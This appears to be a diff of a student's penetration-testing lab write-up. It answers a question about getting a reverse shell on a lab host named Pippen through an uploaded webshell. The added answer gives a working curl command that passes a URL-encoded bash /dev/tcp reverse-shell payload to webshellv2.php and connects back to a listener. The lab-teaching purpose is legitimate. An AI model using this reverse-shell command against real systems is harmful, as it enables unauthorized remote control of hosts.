@@ -37,4 +37,4 @@ A: First, I *ssh*ed into 10.0.17.200 using my username seraphim.gerber. Next, I 
 
 Q: Try this out on Pippen by leveraging an uploaded webshell or reverse shell on pippen to run a similar command to connect back to a listener. You may need to upload a small shell script to make this happen, particularly if you are using the simple-backdoor.php script. Provide a screenshot similar to the one below that shows you invoking the reverse shell on the target via curl or your web browser and catching the connection on your kali box.
 
-A:
+A: For this one, I started the Netcat listener then on the other console ran *curl 'http://10.0.5.25/upload/webshellv2.php?cmd=bash%20-c%20%22bash%20-i%20%3E%26%20/dev/tcp/10.0.17.101/4449%200%3E%261%22'* to start the session.
